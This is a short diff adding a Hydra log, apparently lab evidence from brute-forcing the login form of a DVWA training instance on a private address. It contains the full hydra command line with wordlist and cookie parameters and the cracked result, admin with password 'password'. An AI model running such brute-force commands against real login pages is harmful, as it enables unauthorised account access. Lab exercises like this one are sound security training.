@@ -1,0 +1,2 @@
+# Hydra v9.9 run at 2026-12-18 21:21:21 on 172.18.0.2 http-get-form (hydra -l admin -P wordlists/senhas.txt -V -o evidencias/dvwa.log 172.18.0.2 http-get-form /vulnerabilities/brute/:username=^USER^&password=^PASS^&Login=Login:H=Cookie\: PHPSESSID=<PHPSESSID>; security=low:S=Welcome to the password protected area)
+[80][http-get-form] host: 172.18.0.2   login: admin   password: password
